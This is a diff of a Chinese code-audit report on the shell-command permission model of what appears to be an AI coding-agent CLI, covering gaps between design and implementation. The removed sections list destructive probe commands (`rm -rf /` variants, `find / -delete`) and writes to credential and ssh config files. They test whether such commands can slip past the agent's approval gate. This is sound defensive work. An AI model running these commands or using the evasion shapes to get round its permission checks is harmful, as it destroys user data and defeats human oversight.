+4. **EP-3 + EP-6**（重定向族归一化）：归一化 `\` + 段锚定一起改，并更正 `spec`/注释与实现相反的「Windows same-source」声明。
+5. **EP-4**（`.rules` 热加载闭环 + 测试归真）：把规则文件加入 watcher 关注面与重建触发条件；`test_permission_keys_apply_immediately` 必须改成有内容的断言并删除臆造键 `permissions.bash.allow`。
+6. **EP-8**（守卫改造）：零调用守卫改限定名匹配（`Type::fn`），并顺手给 `PermissionModel::classify` 定归属（接线或退役并 allowlist 带理由）。
+7. **EP-5 / EP-7**（文档与语义）：`Granular` 落地或退役；在 CLAUDE.md/spec 点明「Dangerous 与 Unknown 同裁决」。
+8. **N5 / N6 及性能建议**：末尾空段剔除、`matches_prefix` 零分配、正则集合化，属卫生与热路径优化，可同批清。
+
+## 8. 设计与实现差距（2026-10-04 补审）
+
+**一句话结论**：`doc/permission-model-redesign.md`（2026-09-13 调研定稿，状态「待定夺后立约」）提出的 ask 判定链重构 P0/P1/P2 整体未落地——现行仍是该文档首段点名判死的「`SAFE_PATTERNS` 白名单 + Unknown 兜底 Ask」旧三层模型（`crates/shadow-execpolicy/src/model.rs:132`），landlock+seccomp、新五级判定链、审批三粒度沉淀、无沙箱降级链均未实现，D1/D2/D3 三个决策点仍未定夺，且 007 合约与 crate `CLAUDE.md` 仍逐字描述旧模型（文档未回改）。
+
+### 2) 设计要求 vs 现状
+
+| 设计出处 | 设计要求 | 现状 | 差距类型 | 证据(file:line) |
+| --- | --- | --- | --- | --- |
+| `doc/permission-model-redesign.md:79`（§4.1） | `SAFE_PATTERNS` 整体退役（对齐 codex 删表决定） | `SAFE_PATTERNS` 仍定义、编译并参与 `is_safe` 判定 | 未实现（仍按旧模型） | `doc/permission-model-redesign.md:79`；`crates/shadow-execpolicy/src/model.rs:132-141,176,321` |
+| `doc/permission-model-redesign.md:102`（§4.4 P0） | Linux landlock+seccomp 内嵌（`sys_landlock_*`，kernel≥5.13 运行时探测） | 全仓无 landlock/seccomp 代码；唯一沙箱实现是外挂 bwrap/container | 未实现 | `doc/permission-model-redesign.md:102`；`crates/shadow-sandbox/src/lib.rs:28-35,203-256`（grep `seccomp`/`landlock` 全仓零命中） |
+| `doc/permission-model-redesign.md:64-78`（§4.1） | 新五级判定链：deny → 灾难闭集 → 会话/沉淀 allow → 沙箱内核放行/边界事件 → 无沙箱降级链 | 仍是 deny 规则 → allow/allowlist → 网络规则 → 启发式的旧链（无沙箱边界事件、无灾难闭集冻结、无「其余 Allow」） | 未实现（仍按旧模型） | `doc/permission-model-redesign.md:64-78`；`crates/shadow-execpolicy/src/model.rs:216-270` |
+| `doc/permission-model-redesign.md:83`（§4.2） | 审批对话框三粒度「当次 / 本会话 / 总是（写用户级规则）」+ 规则自动沉淀 | 仅两档：当次 / 本会话；`approve()` 只把整条命令追加进会话 `allowlist`，无「总是」持久层与落盘规则 | 部分实现 | `doc/permission-model-redesign.md:83`；`crates/shadow-tui/src/render/mod.rs:5882-5885`（选项仅 Yes / Yes-session / No）；`crates/shadow-execpolicy/src/model.rs:329-336` |
+| `doc/permission-model-redesign.md:74-79`（§4.1） | 无沙箱降级链：越界写 `check_path` 静态判定 → Ask；网络命令 NETWORK 闭集 → Ask；其余 → Allow | 无该链：未知命令一律 Ask（`Never` 下 Allow）；`check_path` 越界返回错误而非 Ask；不存在「其余 Allow」分支 | 未实现 | `doc/permission-model-redesign.md:74-79`；`crates/shadow-execpolicy/src/model.rs:262-268`；`crates/shadow-sandbox/src/lib.rs:290-303` |
+| `doc/permission-model-redesign.md:103`（§4.4 P1） | macOS Seatbelt（系统内置，CC 同款） | 全仓无 Seatbelt；032 明确排除 | 未实现（roadmap） | `doc/permission-model-redesign.md:103`；`specs/shadow-032-linux-sandbox.spec.md:122` |
+| `doc/permission-model-redesign.md:103`（§4.4 P1） | 网络域级 allowlist（代理中继，socat 形态） | 仅逐字 host 相等 + 可选端口的 `NetworkRule`，无通配/域名/CIDR/代理 | 未实现（roadmap） | `doc/permission-model-redesign.md:103`；`crates/shadow-execpolicy/src/rules.rs:6-24,54-63` |
+| `doc/permission-model-redesign.md:104`（§4.4 P2） | Windows（restricted token / AppContainer）调研立项 | 全仓无实现 | 未实现（roadmap） | `doc/permission-model-redesign.md:104` |
+| `doc/permission-model-redesign.md:110`（§4.5 D1） | D1：灾难集保持 Ask vs 升 Deny | 未定夺；现行 `Dangerous → Ask`（`Never` 下 Allow） | 待定夺（未落地） | `doc/permission-model-redesign.md:110`；`crates/shadow-execpolicy/src/model.rs:262-268` |
+| `doc/permission-model-redesign.md:110`（§4.5 D2） | D2：沙箱默认开 vs 继续 `sandbox.enabled` 默认关 | 未定夺；现行默认关 / `LocalDirect` | 待定夺（未落地） | `doc/permission-model-redesign.md:110`；`doc/hld.md:152`；`crates/shadow-sandbox/src/lib.rs:57` |
+| `doc/permission-model-redesign.md:110`（§4.5 D3） | D3：模式词汇（ask/allow/never）重映射为 manual/auto-allow 语义 | 未定夺；现行仍 ask/allow/never | 待定夺（未落地） | `doc/permission-model-redesign.md:110`；`crates/shadow-cli/src/lib.rs:667-673` |
+| `doc/permission-model-redesign.md:109`（§4.5） | 007 需大改（新合约或原地修订），并波及 035/052/069/074/042/153/169/032/034 | 007 与 `CLAUDE.md` 仍逐字描述旧三层与 `granular`；无新模型合约 | 文档未回改 | `doc/permission-model-redesign.md:109`；`specs/shadow-007-permission-model.spec.md:14-17`；`crates/shadow-execpolicy/CLAUDE.md:5-8` |
+| `specs/shadow-007-permission-model.spec.md:16` | 审批层 `never / ask / granular`（granular 为更细粒度） | `Granular` 与 `Ask` 逐位同判且生产不可达（`approval_policy_for_mode` 只产 Never/Ask） | 偏离 | `specs/shadow-007-permission-model.spec.md:16`；`crates/shadow-execpolicy/src/model.rs:17,265`；`crates/shadow-cli/src/lib.rs:667-673` |
+
+### 3) 明确 deferred / excluded（非差距）
+
+| 项 | 设计出处 | 性质 |
 | --- | --- | --- |
-| 写 `.cargo/config.toml` | **Dangerous** | **Safe**（自动放行） |
-| 写 `.aws/credentials` | **Dangerous** | **Safe** |
-| 写 `.ssh/config` | **Dangerous** | **Safe** |
-| 写 `.gnupg/gpg.conf` | **Dangerous** | **Safe** |
-| 写 `.bashrc` | Dangerous | Dangerous（该族条目无斜杠，侥幸命中） |
-| 写 `.ssh/authorized_keys` | Dangerous | Dangerous（`authorized_keys` 族条目无斜杠） |
-
-后果按族分：`%USERPROFILE%\.cargo\config.toml` 可设 `[target.*.runner]`（构建即执行任意命令）；`.ssh\config` 可注 `ProxyCommand`（下次 ssh 即执行）；`.aws\credentials` 是凭据覆盖。而 `is_sensitive_redirect_target` 的文档注释明确写着「matching is case-insensitive (**Windows same-source**)」——声明与实现相反。
-
-**修法**：归一化时先把 `\` 归一为 `/`（并处理盘符前缀），或把族表条目同时按两种分隔符匹配；补一条 Windows 形的表驱动测试行。
-
-### EP-4（P2）「规则文件热加载」无实现，覆盖测试是同义反复
-
-spec 007 已定决策：「权限规则支持全局/项目配置 + **规则文件热加载**」，并带 `lint-ack` 声明该语义由合约 019 统一覆盖。实际状态：
-
-- **`.rules` 只在启动时读一次**：`shadow-cli/src/lib.rs:521` 的 `load_rules` 有 4 个生产调用点，全部在入口初始化路径（`run.rs:3074`、`rpc.rs:195`、`serve.rs:131`、`interactive.rs:409`），没有任何重读/重建路径。
-- **reload 侧的权限种类不可达**：`ReloadKind::Permission` 全仓只有两处引用——`reload/report.rs:156` 的 match 臂和 `reload/tests.rs:117` 的测试。**没有任何生产代码构造 `ReloadKind::Permission`**，因此 `ReloadScope::Immediate` 也零消费（全仓 grep 只命中 `reload/tests.rs:118`）。
-- **覆盖测试是同义反复**：`test_permission_keys_apply_immediately` 断言的全部内容是
-  ```rust
-  assert_eq!(classify_scope(ReloadKind::Permission, "permissions.bash.allow"), ReloadScope::Immediate);
-  ```
-  而 `classify_scope` 的实现是 `ReloadKind::Permission => ReloadScope::Immediate`——**不看 key，恒真**。另外 `permissions.bash.allow` 这个键**全仓只出现在这一行**（不在 config schema、不在 `shadow.toml.example`、不在 execpolicy 的任何键表里），是臆造键。这个测试在结构与第一轮 FL-2（`test_flag_flip_latch` 同义反复）完全同形。
-- **watcher 也不看 `.rules`**：`shadow-config/src/reload/watcher.rs` 的监控目录不含规则文件路径。
-
-即：spec 007 承诺、`lint-ack` 转移给 019、019 的场景只覆盖「`shadow.toml` 权限类键即时生效」——而那条场景的测试是同义反复。**根因在 `shadow-config`（`ReloadKind`/`classify_scope` 的消费面）与 CLI 的 reload 应用路径**，我将在 `shadow-config` 报告中复核并给出完整结论；此处记录是因为承诺挂在 spec 007（本 crate 的合约）上。
-
-### EP-5（P3）`Granular` 与 `Ask` 同语义且不可达
-
-```rust
-ApprovalPolicy::Ask | ApprovalPolicy::Granular => Decision::Ask,
-```
-
-探针实测三种命令下 `granular` 与 `ask` 裁决逐一相同。构造点全仓 grep：`ApprovalPolicy::Granular` 只出现在枚举定义与这一个 match 臂——CLI 的映射是 `"allow" => Never`、`"never" => Ask + no_approve`、`_ => Ask`（`shadow-cli/src/lib.rs:478-480`），config 也不解析 `granular`。而 spec 007 已定决策与 PRD §808 都把 `granular{sandbox, rules}` 列为第三层策略。属「枚举存在、语义空洞、文档承诺」——与第一轮 FL-1 同族，但危害低（不影响安全裁决，只是文档不实）。
-
-### EP-6（P3）敏感族匹配非段锚定
-
-`SENSITIVE_REDIRECT_FAMILIES.iter().any(|family| normalized.contains(family))` 用的是子串包含，不是段锚定。实测两个方向：
-
-| 命令 | 判定 | 应为 |
-| --- | --- | --- |
-| `echo x > etc/passwd`（相对） | Safe | Dangerous（漏判；仅在 cwd 为 `/` 时有意义） |
-| `echo x > ./etc/passwd` | Safe | Dangerous（同上） |
-| `echo x > notes.key` | Dangerous | 过判（`.key` 子串；fail-safe，无害） |
-| `echo x > x/dev/null` | Dangerous | 过判（`/dev/null` 豁免是精确匹配）；fail-safe |
-
-`..` 穿越不可逃逸这点我实测确认了（`.ssh/../.ssh/id_rsa`、`../../etc/passwd` 都判 Dangerous）。过判方向是 fail-safe，只有相对路径漏判值得在修 EP-3 时顺手按段锚定一起收掉。
-
-### EP-7（P3）`Dangerous` 与 `Unknown` 在决策层不可区分
-
-```rust
-Classification::Safe => Allow,
-Classification::Dangerous | Classification::Unknown => match self.policy { Never => Allow, _ => Ask },
-```
-
-三种策略下 `Dangerous` 与 `Unknown` 产生**逐位相同**的裁决。所以危险表（14 条正则）在决策层的唯一作用是把「本该 Safe」的命令降级——这恰恰是 042/052 依赖的机制（`git status; rm -rf /` 命中 `(;|\|\|?|&&?|\n)\s*(rm|…)` 而非 Safe），所以**不是缺陷**。但 `Classification` 这个三值枚举与 `PermissionModel::classify` 的公开语义（"危险 vs 未知"）在决策上没有对应物，CLAUDE.md 与 spec 007 的「② 启发式分类层（safe/dangerous/unknown）」读起来像是三值各有后果。建议在文档里点明「dangerous 与 unknown 同裁决，区别仅在标签与未来策略扩展」，免得后续维护者以为改危险表能改变裁决。
-
-### EP-8（P3）零调用守卫被同名函数骗过
-
-`PermissionModel::classify`（`model.rs:286`）是 `pub`，我在生产源（截断 `#[cfg(test)]` 之后）里逐行确认它**只有定义、没有任何调用**——唯一调用者是 crate 自己的测试。但 `shadow-cli/tests/invariant_guards.rs` 的 `guard_zero_production_caller` 没有报它。原因我用 Python 复刻守卫算法验证了：
-
-```
-classify 是否被判为有调用: (True, 'Self::classify(key).is_some()')
-```
-
-`has_production_call` 按**裸函数名**在整仓生产源里找 `.name(` / `::name(` / ` name(` / `(name(` 四种形状，而 `security.rs` 里 `SecurityKeyPolicy::classify` 被 `is_security_sensitive` 调用，恰好满足 `::classify(`。于是一个死掉的 `PermissionModel::classify` 被一个同名的**另一个函数**救了。
-
-顺带给出该守卫在 M1 五 crate 上的实测量（我复刻算法跑出来的，含已被 allowlist 豁免的）：
-
-| crate | pub fn 总数 | 零调用数 |
-| --- | ---: | ---: |
-| shadow-core | 306 | 23 |
-| shadow-execpolicy | 21 | 5（全部在 allowlist 内） |
-| shadow-rollout | 23 | 1 |
-| shadow-commands | 10 | 0 |
-| shadow-cli | 60 | 4 |
-
-这是第一轮 PT-1（`hashing.rs` 的守卫「文件清单 + 窄针」双重失效）的**同族第二例**：守卫的匹配面（裸名字）比它要守的语义（具体那个函数）宽，于是同名即豁免。建议守卫改为「限定类型限定名」或「同一 crate 内的定义与调用必须同名同类型」，至少把 M1 之外的 crate（`shadow-ssh` 等，见 `shadow-ssh.md` SS-1/SS-2）也纳入定义扫描。
-
-## 通过的检查项
-
-- **三层求值顺序与优先级**：`deny` 先行 → `allow` 规则/会话 allowlist（**且必须过 `is_chained_destructive` 与 `redirects_to_sensitive_target` 两道降级闸**）→ 网络端点规则 → 启发式 → 策略。`deny_anywhere` 对每个控制操作符后的段分别匹配（`git status; rm x` 被 `rm` 规则拦下），且 `matches_prefix` 用「相等或 prefix+空格」而非裸 `starts_with`（`curlfoo` 不会命中 `curl` 规则）。
-- **052 的整命令纪律真的生效**：`test_approved_prefix_chained_rm_blocked` / `test_deny_rule_survives_prefix_chain` / `test_approved_prefix_with_sensitive_redirect_demoted` 三条把「已批准前缀不得掩护链式危险」钉死，我逐一读过实现路径。
-- **单源纪律（本 crate 是全仓范本）**：
-  - `redirect_targets`（重定向目标抽取）与 `split_segments`（分段）**共用一套引号/转义状态机**，不是第二个解析器；
-  - `is_arithmetic_expansion` 在裸位与双引号两条判断路径上单源（075），有 `test_arithmetic_exemption_single_source` 与 `test_single_source_guard_detects_scattered_literal`（后者主动注入散落字面量证明守卫能抓到）；
-  - `SENSITIVE_REDIRECT_FAMILIES` 是族级表 + `test_family_table_extension_single_source` 证明「加族 = 加一行」；
-  - `SecurityKeyPolicy` 是安全键唯一真源（`shadow-config/src/layers.rs:36` 直接委托，config 侧不再自持 provider 叶子清单）。
-- **069 单次切分**：判断路径一律吃预算好的 `segments`（`test_judgement_paths_do_not_resplit` / `test_evaluate_raw_splits_once`）。
-- **129 前缀顺序正确**：权限门只评估模型命令（`test_bash_command_prefix_permission_scope` 断言 recorder 收到的求值文本恰为 `printf ok`），拼接发生在门后、且整串作为一个 `sh -c` 输入穿沙箱（`test_bash_command_prefix_sandbox_boundary`）。**未发现前缀掩盖分类的漏洞**。
-- **`--no-approve` 真短路**：`apply_no_approve` 只把 Ask 变 Deny，Allow/Deny 原样通过；`evaluate_raw` 保留原始裁决给需要区分 ask/deny 的调用方（032 要求「必须真正短路 ask 流程」）。
-- **逃逸形状抽样（15 条，探针实测）**：`r''m -rf /`、`r\m -rf /`、`$'r'm -rf /`、`rm${IFS}-rf /`、`rm -rf ${HOME}`、`$(echo …)`、`yes | rm -rf /tmp/x`、`sh -c 'rm -rf /'`、`bash -c "rm -rf /"`、`python3 -c …`、`node -e …`、`sudo rm -rf /`、`xargs rm -rf`、`find / -delete` —— **在 Ask / Never / no-approve 三种策略下无一条被静默放行**（Ask 全部 Ask，no-approve 全部 Deny）。引号拼接类（`r''m`）落在 `Unknown` 而非 `Dangerous`，但如 EP-7 所述两者裁决相同，故不构成决策级旁路；这是「正则分类器不是 shell 解析器」的固有边界，值得在文档里明说。
-- **`PermissionKind::FileSystem` 非死枚举**：`shadow-core/src/memory/mod.rs:267,290` 是生产构造点。
-- **零调用 API 的处理方式规范**：`matches_network` / `allowlist` / `policy` / `no_approve` / `rules` / `project_can_override` 六个零调用项**全部在 `ZERO_CALLER_ALLOWLIST` 里带理由**（"rule-layer predicate kept for embedder-side network gating" 等），不是沉默的死代码——这正是第一轮「机制存在、生产零入口」类问题应有的处置形态，值得其他 crate 抄。
-- **代码纪律**：`src/` 零 `unwrap()` / `todo!()` / `unimplemented!()` / `unsafe` / 文件级 allow；唯一的 item 级 `#[allow(clippy::too_many_lines)]`（`redirect_targets`）带 reason；测试里的 `panic!` 全在 `#[cfg(test)]` 之后；`compile()` 的 `expect("static pattern compiles")` 对静态表是合理用法。
-- **验证**：`cargo test -p shadow-execpolicy` **84 passed**；`cargo clippy -p shadow-execpolicy --all-targets` **零警告**；`agent-spec lifecycle --code crates/shadow-execpolicy specs/shadow-007-permission-model.spec.md` **7/7 pass**。
-
-## 建议优先级
-
-1. **EP-1**：唯一的 P1，且是「无需 trust 即可利用」的凭据外泄通道。修法一行（加 `base_url`），但建议同时把 provider 与 web.search 的凭据后缀清单提成一个共享常量，并补表驱动测试——否则第三个凭据面（如 `[lsp]`、`[mcp]` 的远端凭据）还会漏。
-2. **EP-2 / EP-3**：两处 P2 都是「安全族表/规则表被判据形状绕过」，修法都是小改动 + 表驱动测试行；EP-3 还涉及文档与实现相反的声明（Windows same-source），建议一并改正。
-3. **EP-4**：需要跨 crate 决策（实现 `.rules` 热加载，还是把 spec 007 的已定决策删掉并把 `ReloadKind::Permission`/`ReloadScope::Immediate` 按 025 退役）。无论哪条路，`test_permission_keys_apply_immediately` 都必须先改成有内容的断言——它现在的形态会掩盖任意实现状态。
-4. **EP-8**：守卫改造（限定名匹配 + 扩大定义扫描面到全部 crate），属「修一次挡住一类」的投资；顺手把 EP-5 的 `Granular` 与 `PermissionModel::classify` 的归属定下来（实现或退役）。
-5. **EP-6 / EP-7**：文档与注释级收尾。
+| landlock+seccomp、新判定链、审批三粒度、降级链（P0 全量） | `doc/permission-model-redesign.md:102` | 文档状态行「调研定稿，待定夺后立约」——D1/D2/D3 为立约前置决策，尚未成合约，属 roadmap 而非实现缺陷 |
+| macOS Seatbelt / 网络域级 allowlist（P1） | `doc/permission-model-redesign.md:103` | 明示「评估后定」，分阶段路线 |
+| Windows restricted token / AppContainer（P2） | `doc/permission-model-redesign.md:104` | 明示「调研立项」 |
+| 契约波及面 035/052/069/074/042/153/169/032/034 的语义迁移 | `doc/permission-model-redesign.md:109` | 随 P0 立约统一处置，当前旧合约仍有效 |
